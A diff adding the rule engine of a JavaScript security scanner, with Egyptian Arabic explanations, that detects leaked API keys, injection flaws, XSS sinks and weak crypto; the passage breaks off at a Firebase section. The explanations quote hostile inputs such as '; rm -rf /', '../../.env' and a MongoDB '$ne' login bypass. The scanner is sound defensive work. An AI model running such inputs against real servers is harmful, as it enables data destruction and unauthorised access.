@@ -1,0 +1,1474 @@
+/* RADAR — محرك الفحص والإصلاح (بدون أي خدمة مدفوعة) */
+const Kashef = (() => {
+  'use strict';
+  const VERSION = '2026.12.10';
+
+  const SEV = {
+    critical: { w: 20, rank: 0, label: 'حرجة' },
+    high:     { w: 8,  rank: 1, label: 'عالية' },
+    medium:   { w: 3,  rank: 2, label: 'متوسطة' },
+    low:      { w: 1,  rank: 3, label: 'منخفضة' },
+  };
+  const SEV_ORDER = ['critical', 'high', 'medium', 'low'];
+  const CATS = {
+    secrets: 'أسرار ومفاتيح مكشوفة',
+    web: 'ويب وفرونت إند',
+    backend: 'باك إند وسيرفر',
+    firebase: 'Firebase',
+    android: 'Android',
+    ios: 'iOS',
+    flutter: 'Flutter / Dart',
+    ci: 'GitHub Actions',
+    deps: 'مكتبات فيها ثغرات معروفة',
+  };
+
+  /* ---------- اختيار الملفات ---------- */
+  const SKIP_DIR = /(^|\/)(node_modules|\.git|vendor|Pods|build|dist|out|\.dart_tool|\.gradle|\.idea|\.vscode|coverage|\.next|\.nuxt|\.expo|bower_components|__pycache__|\.?venv|Carthage|DerivedData|\.fvm|\.pub-cache|\.symlinks|ephemeral)\//;
+  const SCAN_EXT = /\.(m?js|cjs|jsx|ts|tsx|vue|svelte|astro|html?|php\d?|py|java|kt|kts|swift|m|mm|h|dart|xml|plist|rules|json|ya?ml|properties|gradle|rb|go|cs|sh|toml|ini|cfg|conf|txt|lock|mod)$/i;
+  const SCAN_NAME = /(^|\/)(\.env(\.[\w.-]+)?|\.gitignore|Dockerfile|Podfile)$/;
+  const SKIP_FILE = /\.min\.(js|css)$|\.(g|freezed|gr|mocks)\.dart$|\.map$|(^|\/)(yarn\.lock|pnpm-lock\.yaml|Podfile\.lock|Cargo\.lock|Gemfile\.lock)$/i;
+  const DEP_FILES = /(^|\/)(package\.json|package-lock\.json|pubspec\.yaml|pubspec\.lock|requirements\.txt|composer\.lock|build\.gradle(\.kts)?|go\.mod)$/;
+  const MAX_BYTES = 512 * 1024;
+
+  function shouldFetch(path, size) {
+    if (SKIP_DIR.test(path)) return false;
+    if (size > MAX_BYTES && !/package-lock\.json$/.test(path)) return false;
+    if (DEP_FILES.test(path)) return true;
+    if (SKIP_FILE.test(path)) return false;
+    return SCAN_EXT.test(path) || SCAN_NAME.test(path);
+  }
+  const isTestPath = p => /(^|\/)(tests?|__tests__|spec|specs|examples?|samples?|demos?|fixtures?|mocks?|docs?)\//i.test(p) || /\.(test|spec)\.\w+$/i.test(p);
+
+  /* ---------- أدوات ---------- */
+  const R = {
+    js: /\.(m?js|cjs|jsx|ts|tsx|vue|svelte|astro)$/i,
+    web: /\.(m?js|cjs|jsx|ts|tsx|vue|svelte|astro|html?)$/i,
+    node: /\.(m?js|cjs|ts)$/i,
+    php: /\.php\d?$/i,
+    py: /\.py$/i,
+    jvm: /\.(java|kt|kts)$/i,
+    apple: /\.(swift|m|mm|h)$/i,
+    swift: /\.swift$/i,
+    dart: /\.dart$/i,
+    manifest: /AndroidManifest\.xml$/i,
+    xml: /\.xml$/i,
+    plist: /\.plist$/i,
+    rules: /\.rules$/i,
+    rtdb: /(^|\/)database(\.rules)?\.json$/i,
+    wf: /(^|\/)\.github\/workflows\/[^/]+\.ya?ml$/i,
+    code: /\.(m?js|cjs|jsx|ts|tsx|vue|svelte|astro|html?|php\d?|py|java|kt|kts|swift|m|mm|dart|rb|go|cs|sh|ya?ml|xml|plist|properties|gradle|json|toml|ini|cfg|conf)$|(^|\/)\.env|Dockerfile$/i,
+    mobile: /\.(java|kt|kts|swift|m|mm|dart)$/i,
+    noSecretScan: /(^|\/)(package-lock\.json|composer\.lock|pubspec\.lock)$|\.(md|txt|lock)$/i,
+  };
+  const PLACEHOLDER = /^(your|my[_-]?|xxx|x{4,}|change|example|sample|dummy|placeholder|insert|enter|replace|todo|null|none|undefined|false|true|password|secret|token|test|<|\$\{|\{\{|%|process\.env|import\.meta|env\(|os\.environ|getenv|\*+$|\.{3})|(here|_here|xxxx|\.\.\.)$/i;
+
+  function entropy(s) {
+    const f = {};
+    for (const c of s) f[c] = (f[c] || 0) + 1;
+    let e = 0;
+    for (const k in f) { const p = f[k] / s.length; e -= p * Math.log2(p); }
+    return e;
+  }
+  const mask = s => s.length <= 8 ? '•'.repeat(s.length) : s.slice(0, 4) + '•'.repeat(Math.min(12, s.length - 6)) + s.slice(-2);
+  const rx = (re, flags) => new RegExp(re.source, flags);
+
+  /* ---------- القواعد ---------- */
+  // sev: الخطورة | files: نوع الملفات | re: سطر واحد | mre: على الملف كله
+  // when(m, line, ctx): ترجع false للتجاهل أو خطورة بديلة
+  // fix: إصلاح أوتوماتيك { to(match, line) → السطر الجديد, safe, note }
+  const RULES = [
+    /* ===== أسرار ===== */
+    { id: 'aws-key', cat: 'secrets', sev: 'critical', secret: 1,
+      title: 'مفتاح AWS مكتوب في الكود',
+      why: 'أي حد يشوف الريبو يقدر يستخدم حسابك على AWS ويصرف عليه أو يسرق بياناتك.',
+      fix: 'اعمل Deactivate للمفتاح فورًا من AWS IAM واعمل واحد جديد، وحطه في متغير بيئة على السيرفر بس.',
+      re: /\b(AKIA|ASIA)[0-9A-Z]{16}\b/ },
+    { id: 'private-key', cat: 'secrets', sev: 'critical', secret: 1,
+      title: 'مفتاح خاص (Private Key) مرفوع في الريبو',
+      why: 'المفتاح الخاص بيدّي أي حد صلاحية ينتحل شخصية سيرفرك أو يفك تشفير بياناتك.',
+      fix: 'اعتبر المفتاح محروق: ولّد واحد جديد، واحذفه من الريبو وضيفه لـ .gitignore.',
+      re: /-----BEGIN (RSA |EC |DSA |OPENSSH |PGP |ENCRYPTED )?PRIVATE KEY( BLOCK)?-----/ },
+    { id: 'service-account', cat: 'secrets', sev: 'critical',
+      title: 'ملف Service Account لـ Firebase/Google Cloud مرفوع',
+      why: 'الملف ده بيدّي صلاحيات أدمن كاملة على مشروع Firebase ويتخطى كل الـ Security Rules.',
+      fix: 'امسح المفتاح من Google Cloud Console ← IAM ← Service Accounts، واعمل واحد جديد ومتحطوش في الريبو أبدًا.',
+      files: /\.json$/i, re: /"type"\s*:\s*"service_account"/ },
+    { id: 'github-token', cat: 'secrets', sev: 'critical', secret: 1,
+      title: 'توكن GitHub مكتوب في الكود',
+      why: 'التوكن ده بيفتح حسابك على GitHub لأي حد — ممكن يمسح ريبوهاتك أو يزرع كود خبيث.',
+      fix: 'امسحه فورًا من GitHub ← Settings ← Developer settings ← Tokens.',
+      re: /\b(ghp|gho|ghu|ghs|ghr)_[A-Za-z0-9]{36}\b|\bgithub_pat_[A-Za-z0-9_]{60,}\b/ },
+    { id: 'ai-key', cat: 'secrets', sev: 'critical', secret: 1,
+      title: 'مفتاح خدمة AI مكشوف (OpenAI / Anthropic / Groq)',
+      why: 'أي حد ياخد المفتاح يستهلك رصيدك أو الحد المجاني بتاعك ويتقفل حسابك.',
+      fix: 'الغي المفتاح من لوحة الخدمة واعمل جديد، ونادي الـ API من سيرفر أو Cloud Function مش من التطبيق.',
+      re: /\bsk-ant-[A-Za-z0-9_-]{20,}|\bsk-(proj-)?[A-Za-z0-9_-]{32,}\b|\bgsk_[A-Za-z0-9]{40,}\b/ },
+    { id: 'stripe-live', cat: 'secrets', sev: 'critical', secret: 1,
+      title: 'مفتاح Stripe الحقيقي (live) مكشوف',
+      why: 'المفتاح ده يقدر يعمل عمليات دفع واسترجاع فلوس على حسابك.',
+      fix: 'اعمل Roll للمفتاح من Stripe Dashboard وخليه على السيرفر بس.',
+      re: /\b(sk|rk)_live_[0-9a-zA-Z]{20,}\b/ },
+    { id: 'bot-token', cat: 'secrets', sev: 'high', secret: 1,
+      title: 'توكن بوت (Telegram / Discord / Slack) مكشوف',
+      why: 'اللي معاه التوكن يتحكم في البوت بالكامل ويقدر يبعت باسمه أو يمسح السيرفر.',
+      fix: 'اعمل Reset للتوكن من لوحة المطورين، واقراه من متغير بيئة.',
+      re: /\b\d{8,10}:AA[0-9A-Za-z_-]{33}\b|\b[MN][A-Za-z\d]{23,25}\.[\w-]{6}\.[\w-]{27,38}\b|\bxox[baprs]-[0-9A-Za-z-]{10,}\b|hooks\.slack\.com\/services\/T\w+\/B\w+\/\w+/ },
+    { id: 'db-url', cat: 'secrets', sev: 'high', secret: 1,
+      title: 'رابط قاعدة بيانات فيه الباسورد',
+      why: 'الرابط ده بيدّي دخول مباشر لقاعدة البيانات من أي مكان.',
+      fix: 'غيّر باسورد قاعدة البيانات، وحط الرابط في متغير بيئة (DATABASE_URL).',
+      re: /\b(mongodb(\+srv)?|postgres(ql)?|mysql|mariadb|redis|amqp|mssql):\/\/[^:\s"'\/@]+:([^@\s"'\/]{3,})@[^\s"']+/i,
+      when: m => !PLACEHOLDER.test(m[4]) && !/^(pass(word)?|pwd|\$\{?\w+\}?)$/i.test(m[4]) },
+    { id: 'google-key', cat: 'secrets', sev: 'medium', secret: 1,
+      title: 'مفتاح Google API في الكود',
+      why: 'لو ده مفتاح Firebase فهو مش سر لوحده (الحماية في الـ Rules). لكن لو مفتاح Gemini أو Maps أو YouTube من غير قيود، أي حد يقدر يستهلكه على حسابك.',
+      fix: 'من Google Cloud Console ← Credentials: حدّد المفتاح بالدومين أو الـ package name، ومفاتيح Gemini تتنادى من السيرفر بس.',
+      re: /\bAIza[0-9A-Za-z_-]{35}\b/,
+      when: (m, line, ctx) => /generativelanguage|gemini|GoogleGenerativeAI|genai|maps\.googleapis|youtube\/v3/i.test(ctx.text) ? 'high'
+        : (/google-services\.json$|GoogleService-Info\.plist$|firebase/i.test(ctx.path) || /firebaseConfig|initializeApp|FirebaseOptions/i.test(ctx.text)) ? 'low' : 'medium' },
+    { id: 'jwt-secret', cat: 'secrets', sev: 'high',
+      title: 'سر الـ JWT مكتوب في الكود',
+      why: 'اللي يعرف السر يقدر يصنع توكن لأي يوزر (حتى الأدمن) ويدخل من غير باسورد.',
+      fix: 'استخدم process.env.JWT_SECRET بقيمة عشوائية طويلة، وغيّر السر الحالي.',
+      files: R.code, re: /jwt\.(sign|verify)\([^)]*?,\s*["'`]([^"'`]{4,})["'`]/,
+      when: m => !PLACEHOLDER.test(m[2]) },
+    { id: 'generic-secret', cat: 'secrets', sev: 'high', secret: 2,
+      title: 'باسورد أو مفتاح سري مكتوب كنص صريح',
+      why: 'أي قيمة سرية مكتوبة في الكود بتبقى مكشوفة لكل اللي يوصل للريبو أو للتطبيق بعد ما يتفك.',
+      fix: 'انقل القيمة لمتغير بيئة على السيرفر، وغيّر القيمة القديمة لأنها اتكشفت خلاص.',
+      files: R.code,
+      re: /["']?\b([A-Za-z0-9_]*(?:api[_-]?key|apikey|secret|token|passwd|password|private[_-]?key|access[_-]?key|client[_-]?secret|auth[_-]?key)[A-Za-z0-9_]*)\b["']?\s*(?::|=|=>)\s*["'`]([^"'`\s]{8,})["'`]/i,
+      when: (m, line, ctx) => {
+        const name = m[1], v = m[2];
+        if (PLACEHOLDER.test(v) || /^https?:|^\/|\.(png|jpe?g|svg|json|js)$/i.test(v)) return false;
+        if (/(type|name|key_?name|field|label|hint|header|url|endpoint|route|path|length|expires?|storage_?key|prefs?_?key)$/i.test(name)) return false;
+        if (/^AIza|^(AKIA|ASIA)|^(gh[pousr]_|github_pat_)|^sk-|^gsk_|^(sk|rk)_live_/.test(v)) return false; // قواعد أدق بتمسكها
+        if (/pass(wd|word)?/i.test(name)) return v.length >= 6 && entropy(v) >= 2.5 ? 'high' : false;
+        return entropy(v) >= 3.3 ? 'high' : false;
+      } },
+
+    /* ===== ويب ===== */
+    { id: 'eval', cat: 'web', sev: 'high',
+      title: 'استخدام eval لتشغيل نص ككود',
+      why: 'لو أي جزء من النص جاي من اليوزر أو من الرابط، المهاجم يشغّل أي كود جوه موقعك (XSS / Code Injection).',
+      fix: 'استخدم JSON.parse للبيانات، أو object map بدل تكوين كود كنص.',
+      files: R.web, re: /(^|[^.\w$])eval\s*\(/,
+      when: (m, line) => /req\.(body|query|params)|location\.|\.value\b|prompt\(/.test(line) ? 'critical' : 'high' },
+    { id: 'eval-lib', cat: 'backend', sev: 'critical',
+      title: 'تقييم معادلة أو كود جاي من اليوزر (mathjs / vm)',
+      why: 'mathjs.eval و vm.runInContext مش sandbox حقيقي — المدخل المقصود يقدر يوصل لـ process ويشغّل أوامر على السيرفر.',
+      fix: 'متقيّمش مدخلات اليوزر. لو محتاج آلة حاسبة استخدم parser محدود (math.parse مع whitelist للعمليات).',
+      files: /\.(m?js|cjs|ts)$/i, re: /\b(mathjs|math|vm|safeEval|staticEval)\.(eval|evaluate|runInNewContext|runInThisContext|runInContext)\s*\(\s*req\./ },
+    { id: 'new-function', cat: 'web', sev: 'medium',
+      title: 'new Function بتحوّل نص لكود',
+      why: 'نفس خطورة eval: أي مدخلات من اليوزر توصل هنا تتنفذ ككود.',
+      fix: 'استبدلها بدالة عادية أو جدول قرارات (lookup object).',
+      files: R.web, re: /new\s+Function\s*\(/ },
+    { id: 'timer-string', cat: 'web', sev: 'medium',
+      title: 'setTimeout / setInterval بنص بدل دالة',
+      why: 'النص بيتنفذ زي eval بالظبط.',
+      fix: 'مرّر دالة: setTimeout(() => doThing(), 500)',
+      files: R.web, re: /\bset(Timeout|Interval)\s*\(\s*["'`]/ },
+    { id: 'inner-html', cat: 'web', sev: 'medium',
+      title: 'innerHTML بقيمة متغيرة (احتمال XSS)',
+      why: 'لو القيمة فيها بيانات من اليوزر أو من قاعدة البيانات، أي حد يقدر يحط <script> أو <img onerror> ويسرق جلسات الزوار.',
+      fix: 'لو بتعرض نص استخدم textContent. لو محتاج HTML فعلًا، نضّفه الأول بـ DOMPurify.sanitize().',
+      files: R.web, re: /\.(innerHTML|outerHTML)\s*(\+?=)\s*(.+)$/,
+      when: m => {
+        const rhs = m[3].trim().replace(/;\s*$/, '');
+        if (/^(["'])[^"'`]*\1$/.test(rhs) || /^`[^`$]*`$/.test(rhs) || /^(""|''|``)$/.test(rhs)) return false;
+        if (/DOMPurify|sanitize|escapeHtml|escape\(|esc\(/i.test(rhs)) return false;
+        return /location|search|hash|params|query|input|\.value|prompt|message|comment|name|data|res(ponse)?\b|json|user/i.test(rhs) ? 'high' : 'medium';
+      },
+      fix_: { safe: false, note: 'غيّرتها لـ textContent — لو كنت قاصد تعرض HTML (تاجات) راجع الشكل بعد الإصلاح.',
+        to: (m, line) => /</.test(m[3]) || /\+=/.test(m[2]) || /marked|markdown|md\.render|render|html|template|sanitize|purify/i.test(m[3]) ? null : line.replace(/\.(innerHTML|outerHTML)(\s*=)/, '.textContent$2') } },
+    { id: 'insert-html', cat: 'web', sev: 'medium',
+      title: 'insertAdjacentHTML / document.write بقيمة متغيرة',
+      why: 'نفس خطر innerHTML: أي بيانات خارجية تتحقن ككود في الصفحة.',
+      fix: 'ابني العناصر بـ createElement و textContent، أو نضّف القيمة بـ DOMPurify.',
+      files: R.web, re: /(insertAdjacentHTML\s*\([^,]+,|document\.write(ln)?\s*\()\s*([^)]*)/,
+      when: m => !/^\s*(["'])[^"'`]*\1\s*\)?\s*;?\s*$/.test(m[3]) && !/DOMPurify|sanitize|escape/i.test(m[3]) },
+    { id: 'react-dangerous', cat: 'web', sev: 'medium',
+      title: 'dangerouslySetInnerHTML / v-html من غير تنضيف',
+      why: 'React و Vue بيحموك من XSS أوتوماتيك، والخاصية دي بتلغي الحماية دي.',
+      fix: 'نضّف المحتوى: { __html: DOMPurify.sanitize(html) } أو اعرضه كنص عادي.',
+      files: R.web, re: /dangerouslySetInnerHTML\s*=\s*\{\{\s*__html\s*:\s*(?!\s*(DOMPurify|sanitize))|\sv-html\s*=\s*["'](?!\s*(sanitize|\$sanitize))/ },
+    { id: 'postmessage-star', cat: 'web', sev: 'medium',
+      title: 'postMessage بيبعت لأي موقع ("*")',
+      why: 'أي موقع فاتح صفحتك في iframe أو popup يستقبل الرسالة ويقرا البيانات اللي فيها.',
+      fix: 'حدد الدومين المستقبل: win.postMessage(data, "https://your-domain.com")',
+      files: R.web, re: /\.postMessage\s*\(.*,\s*["']\*["']\s*\)/,
+      fix_: { safe: false, note: 'حطيت window.location.origin — لو بتبعت لدومين تاني اكتبه بدلها.',
+        to: (m, line) => line.replace(/,\s*["']\*["']\s*\)/, ', window.location.origin)') } },
+    { id: 'message-origin', cat: 'web', sev: 'medium',
+      title: 'استقبال postMessage من غير التأكد من المصدر',
+      why: 'أي موقع يقدر يبعت رسائل مزيفة لصفحتك وينفذ أوامر باسم اليوزر.',
+      fix: 'في أول الـ handler: if (event.origin !== "https://your-domain.com") return;',
+      files: R.web, re: /addEventListener\s*\(\s*["']message["']/,
+      when: (m, line, ctx) => !/\.origin\b/.test(ctx.text) },
+    { id: 'storage-token', cat: 'web', sev: 'medium',
+      title: 'توكن أو باسورد متخزن في localStorage',
+      why: 'أي ثغرة XSS في الموقع تقدر تقرا localStorage كله وتسرق جلسة اليوزر.',
+      fix: 'خزّن جلسة الدخول في Cookie بخاصية HttpOnly و Secure من السيرفر، ومتخزنش باسوردات على الجهاز أبدًا.',
+      files: R.web, re: /(local|session)Storage\.setItem\s*\(\s*["'`][^"'`]*(token|jwt|auth|password|passwd|secret|session)/i,
+      when: m => /password|passwd/i.test(m[2]) ? 'high' : 'medium' },
+    { id: 'weak-random', cat: 'web', sev: 'medium',
+      title: 'Math.random لتوليد كود أو توكن',
+      why: 'Math.random مش عشوائي فعلًا وممكن يتوقع، فأكواد التحقق والتوكنات تبقى قابلة للتخمين.',
+      fix: 'استخدم crypto.getRandomValues() في المتصفح أو crypto.randomBytes() / crypto.randomInt() في Node.',
+      files: R.code, re: /Math\.random\s*\(\s*\)/,
+      when: (m, line) => /token|secret|otp|password|passwd|salt|nonce|session|verif|reset|coupon|invite/i.test(line) },
+    { id: 'http-url', cat: 'web', sev: 'low',
+      title: 'اتصال بـ http من غير تشفير',
+      why: 'أي حد على نفس الشبكة (واي فاي كافيه مثلًا) يقدر يقرا أو يعدّل البيانات اللي رايحة وجاية.',
+      fix: 'استخدم https:// — وتأكد إن السيرفر شغال بشهادة SSL.',
+      files: /\.(m?js|cjs|jsx|ts|tsx|vue|svelte|html?|php|py|java|kt|swift|m|dart)$/i,
+      re: /["'`(]http:\/\/(?!localhost|127\.|0\.0\.0\.0|10\.|192\.168\.|172\.(1[6-9]|2\d|3[01])\.|\[::1\]|www\.w3\.org|w3\.org|schemas\.|ns\.adobe|purl\.org|xmlpull|apache\.org\/licenses|www\.apache\.org|example\.|[\w.-]*\.local\b|[\w.-]*\.test\b)[\w.-]+/i,
+      when: (m, line, ctx) => /xmlns|DOCTYPE|license|@see|\* |^\s*\/\//i.test(line) ? false : (R.mobile.test(ctx.path) ? 'medium' : 'low'),
+      fix_: { safe: false, note: 'غيّرتها لـ https — اتأكد إن الدومين ده بيدعم https قبل ما تعمل Merge.',
+        to: (m, line) => line.replace(/(["'`(])http:\/\/(?!localhost|127\.|10\.|192\.168\.)/, '$1https://') } },
+
+    /* ===== باك إند ===== */
+    { id: 'sql-injection', cat: 'backend', sev: 'high',
+      title: 'استعلام SQL متكوّن بدمج نصوص (SQL Injection)',
+      why: 'المهاجم يقدر يكتب في الخانة كود SQL يقرا كل الجداول أو يمسحها أو يدخل كأدمن من غير باسورد.',
+      fix: 'استخدم Prepared Statements: db.query("SELECT * FROM users WHERE id = ?", [id]) — ومتدمجش مدخلات في نص الاستعلام أبدًا.',
+      files: /\.(m?js|cjs|ts|php\d?|py|java|kt|dart|rb|go|cs)$/i,
+      re: /\b(SELECT\s.+\sFROM|INSERT\s+INTO|UPDATE\s+\w+\s+SET|DELETE\s+FROM)\b[^;]*?(["'`]\s*(\+|\.)\s*\$?[\w$]|\$\{[^}]+\}|\$_(GET|POST|REQUEST|COOKIE)|\{\s*\w+\s*\}["']|%s["']\s*%|["']\s*\.\s*\$\w+|\$\w+[^?]*["'])/i,
+      when: (m, line, ctx) => {
+        if (R.py.test(ctx.path) && /\{\s*\w+\s*\}/.test(m[0]) && !/\bf["']/.test(line)) return false;
+        if (R.dart.test(ctx.path) && !/\$\{?\w/.test(m[0])) return false;
+        return /\$_(GET|POST|REQUEST|COOKIE)|req\.(query|body|params)|request\.(args|form|GET|POST)/.test(line) ? 'critical' : 'high';
+      } },
+    { id: 'cmd-injection', cat: 'backend', sev: 'critical',
+      title: 'تشغيل أوامر نظام بمدخلات متغيرة (Command Injection)',
+      why: 'لو المتغير جاي من اليوزر، المهاجم يضيف ; rm -rf / أو يفتح Shell على سيرفرك.',
+      fix: 'استخدم execFile / spawn مع مصفوفة arguments، أو subprocess.run([...]) من غير shell=True، ومتدمجش نصوص في الأمر.',
+      files: /\.(m?js|cjs|ts|py|php\d?|rb)$/i,
+      re: /\b(exec|execSync)\s*\(\s*(`[^`]*\$\{|[^)]*\+\s*[\w$])|\bos\.system\s*\(\s*(f["']|[^)]*[+%])|\bsubprocess\.\w+\([^)]*shell\s*=\s*True|\b(system|exec|shell_exec|passthru|popen|proc_open)\s*\([^)]*\$_(GET|POST|REQUEST|COOKIE)/,
+      when: (m, line, ctx) => {
+        if (/^(exec|execSync)$/.test(m[1] || '') && !/child_process|shelljs/.test(ctx.text)) return false;
+        if (/shell\s*=\s*True/.test(m[0]) && !/f["']|\+|%|format\(/.test(line)) return 'medium';
+        return 'critical';
+      } },
+    { id: 'php-eval', cat: 'backend', sev: 'critical',
+      title: 'PHP بينفذ أو بيعمل include لمدخلات اليوزر',
+      why: 'المهاجم يشغّل كود PHP على سيرفرك أو يقرا ملفات زي config.php.',
+      fix: 'متستخدمش eval خالص، وفي include استخدم قائمة ملفات مسموحة (whitelist).',
+      files: R.php, re: /\b(eval|assert|create_function)\s*\(\s*\$|\b(include|require)(_once)?\s*\(?\s*[^;]*\$_(GET|POST|REQUEST|COOKIE)/ },
+    { id: 'php-xss', cat: 'backend', sev: 'high',
+      title: 'طباعة مدخلات اليوزر مباشرة في الصفحة (XSS)',
+      why: 'أي حد يبعت لينك فيه <script> ويسرق كوكيز الزوار أو الأدمن.',
+      fix: 'echo htmlspecialchars($_GET["x"], ENT_QUOTES, "UTF-8");',
+      files: R.php, re: /\b(echo|print)\b[^;]*\$_(GET|POST|REQUEST|COOKIE)/,
+      when: (m, line) => !/htmlspecialchars|htmlentities|intval|\(int\)|filter_var|strip_tags/.test(line) },
+    { id: 'unsafe-deserialize', cat: 'backend', sev: 'high',
+      title: 'فك بيانات بطريقة غير آمنة (Deserialization)',
+      why: 'pickle و yaml.load و unserialize ممكن ينفذوا كود لو البيانات جاية من برّه.',
+      fix: 'استخدم json أو yaml.safe_load، ومتعملش unserialize لمدخلات يوزر.',
+      files: /\.(py|php\d?|m?js|cjs|ts)$/i,
+      re: /\bserialize\.unserialize\s*\(|\bpickle\.loads?\s*\(|\byaml\.load\s*\((?![^)]*(SafeLoader|CSafeLoader|BaseLoader))|\bunserialize\s*\(\s*\$_(GET|POST|REQUEST|COOKIE)/,
+      fix_: { safe: true, to: (m, line) => /yaml\.load\s*\(/.test(m[0]) && !/Loader\s*=/.test(line) ? line.replace(/\byaml\.load\s*\(/, 'yaml.safe_load(') : null } },
+    { id: 'py-eval', cat: 'backend', sev: 'high',
+      title: 'Python eval / exec',
+      why: 'أي نص يوصل للدالة دي يتنفذ ككود Python على السيرفر.',
+      fix: 'استخدم ast.literal_eval للقيم البسيطة أو json.loads.',
+      files: R.py, re: /(^|[^.\w])(eval|exec)\s*\(/,
+      when: (m, line) => !/literal_eval/.test(line) },
+    { id: 'tls-off', cat: 'backend', sev: 'high',
+      title: 'التحقق من شهادة SSL مقفول',
+      why: 'الاتصال "مشفر" بالاسم بس — أي حد في النص يقدر يعمل نفسه السيرفر ويقرا كل حاجة (Man-in-the-Middle).',
+      fix: 'شيل الإعداد ده، ولو السيرفر عنده شهادة خاصة ضيفها كـ CA بدل ما تقفل التحقق.',
+      files: R.code, re: /rejectUnauthorized\s*:\s*false|NODE_TLS_REJECT_UNAUTHORIZED\s*=\s*["']?0|\bverify\s*=\s*False\b|CURLOPT_SSL_VERIFYPEER\s*,\s*(false|0)/,
+      fix_: { safe: true, to: (m, line) => line
+        .replace(/rejectUnauthorized\s*:\s*false/, 'rejectUnauthorized: true')
+        .replace(/NODE_TLS_REJECT_UNAUTHORIZED\s*=\s*(["']?)0\1/, 'NODE_TLS_REJECT_UNAUTHORIZED = $11$1')
+        .replace(/\bverify\s*=\s*False\b/, 'verify=True')
+        .replace(/(CURLOPT_SSL_VERIFYPEER\s*,\s*)(false|0)/, '$1true') } },
+    { id: 'debug-on', cat: 'backend', sev: 'medium',
+      title: 'وضع الـ Debug شغال في الكود',
+      why: 'صفحات الأخطاء بتكشف الكود والمسارات والإعدادات، وفي Flask بتفتح console ينفّذ أي كود.',
+      fix: 'خلّي الـ debug يتحدد من متغير بيئة ويكون مقفول في الإنتاج.',
+      files: R.py, re: /\.run\s*\([^)]*debug\s*=\s*True|^\s*DEBUG\s*=\s*True\b/,
+      fix_: { safe: true, to: (m, line) => line.replace(/debug\s*=\s*True/, 'debug=False').replace(/^(\s*DEBUG\s*=\s*)True\b/, '$1False') } },
+    { id: 'path-traversal', cat: 'backend', sev: 'high',
+      title: 'قراءة ملف بمسار جاي من اليوزر (Path Traversal)',
+      why: 'المهاجم يبعت ../../.env ويقرا أي ملف على السيرفر.',
+      fix: 'استخدم path.basename() واتأكد إن المسار النهائي جوه الفولدر المسموح.',
+      files: /\.(m?js|cjs|ts|py|php\d?)$/i,
+      re: /(readFile(Sync)?|createReadStream|sendFile|download|open|file_get_contents|fopen|readfile)\s*\([^)]*(req\.(query|params|body)|request\.(args|form|GET)|\$_(GET|POST|REQUEST))/ },
+    { id: 'open-redirect', cat: 'backend', sev: 'medium',
+      title: 'تحويل لأي رابط جاي من اليوزر (Open Redirect)',
+      why: 'يتستخدم في التصيد: لينك شكله من موقعك بيودّي على موقع مزيف.',
+      fix: 'اسمح بالتحويل لمسارات داخلية بس (تبدأ بـ / ومش //).',
+      files: /\.(m?js|cjs|ts|py|php\d?)$/i,
+      re: /(res\.redirect|redirect)\s*\(\s*(req\.(query|params|body)|request\.args)|header\s*\(\s*["']Location:\s*["']?\s*\.\s*\$_(GET|REQUEST)/ },
+    { id: 'nosql-injection', cat: 'backend', sev: 'high',
+      title: 'استعلام MongoDB بكائن جاي من اليوزر مباشرة',
+      why: 'المهاجم يبعت {"$ne": null} مكان الباسورد ويدخل من غير ما يعرفه.',
+      fix: 'حوّل القيم لنص String(req.body.email) أو استخدم مكتبة validation زي zod.',
+      files: /\.(m?js|cjs|ts)$/i, re: /\.(find|findOne|updateOne|deleteOne|deleteMany|updateMany)\s*\(\s*req\.(body|query)\s*[,)]/ },
+    { id: 'cors-creds', cat: 'backend', sev: 'high',
+      title: 'CORS مفتوح لكل المواقع مع الكوكيز',
+      why: 'أي موقع يقدر يبعت طلبات باسم اليوزر المسجّل ويقرا الرد.',
+      fix: 'حدد الدومينات المسموحة: cors({ origin: ["https://your-domain.com"], credentials: true })',
+      files: /\.(m?js|cjs|ts|py|php\d?)$/i,
+      mre: /origin\s*:\s*(["']\*["']|true)[\s\S]{0,120}?credentials\s*:\s*true|credentials\s*:\s*true[\s\S]{0,120}?origin\s*:\s*(["']\*["']|true)/g },
+    { id: 'jwt-none', cat: 'backend', sev: 'critical',
+      title: 'JWT بيقبل خوارزمية none',
+      why: 'أي حد يعمل توكن من غير توقيع خالص والسيرفر يصدّقه.',
+      fix: 'حدد الخوارزمية: jwt.verify(token, secret, { algorithms: ["HS256"] })',
+      files: R.code, re: /algorithms\s*:\s*\[[^\]]*["']none["']/i },
+    { id: 'cookie-flags', cat: 'backend', sev: 'medium',
+      title: 'كوكي من غير حماية HttpOnly / Secure',
+      why: 'من غير HttpOnly أي سكريبت (XSS) يقرا الكوكي، ومن غير Secure بتتبعت على http.',
+      fix: 'httpOnly: true, secure: true, sameSite: "lax"',
+      files: /\.(m?js|cjs|ts)$/i, re: /\b(httpOnly|secure)\s*:\s*false\b/,
+      fix_: { safe: true, to: (m, line) => line.replace(/\b(httpOnly|secure)(\s*:\s*)false\b/g, '$1$2true') } },
+    { id: 'weak-hash', cat: 'backend', sev: 'medium',
+      title: 'تشفير باسوردات بـ MD5 أو SHA1',
+      why: 'MD5 و SHA1 بيتكسروا في ثواني بجداول جاهزة — لو الداتابيز اتسربت كل الباسوردات تبان.',
+      fix: 'استخدم bcrypt أو argon2 للباسوردات (password_hash في PHP).',
+      files: R.code, re: /createHash\s*\(\s*["'](md5|sha1)["']|\b(md5|sha1)\s*\(\s*\$|hashlib\.(md5|sha1)\s*\(|MessageDigest\.getInstance\s*\(\s*"(MD5|SHA-?1)"/i,
+      when: (m, line) => /pass|pwd|secret|token|auth/i.test(line) ? 'high' : 'low' },
+    { id: 'weak-cipher', cat: 'backend', sev: 'medium',
+      title: 'تشفير ضعيف (DES / ECB / RC4)',
+      why: 'الأنواع دي بتتكسر أو بتكشف شكل البيانات حتى وهي متشفرة.',
+      fix: 'استخدم AES/GCM/NoPadding مع IV عشوائي جديد لكل رسالة.',
+      files: R.code, re: /Cipher\.getInstance\s*\(\s*"(DES|DESede|RC4|AES"|AES\/ECB)|createCipheriv?\s*\(\s*["'](des|rc4|aes-\d+-ecb)/i },
+    { id: 'hardcoded-iv', cat: 'backend', sev: 'high',
+      title: 'مفتاح تشفير ثابت مكتوب في الكود',
+      why: 'أي حد يفك التطبيق ياخد المفتاح ويفك كل البيانات المتشفرة.',
+      fix: 'خزّن المفاتيح في Android Keystore / iOS Keychain أو على السيرفر.',
+      files: R.code, re: /new\s+SecretKeySpec\s*\(\s*"[^"]+"\s*\.getBytes|SecretKeySpec\s*\(\s*"[^"]{8,}"/ },
+
+    /* ===== Firebase ===== */
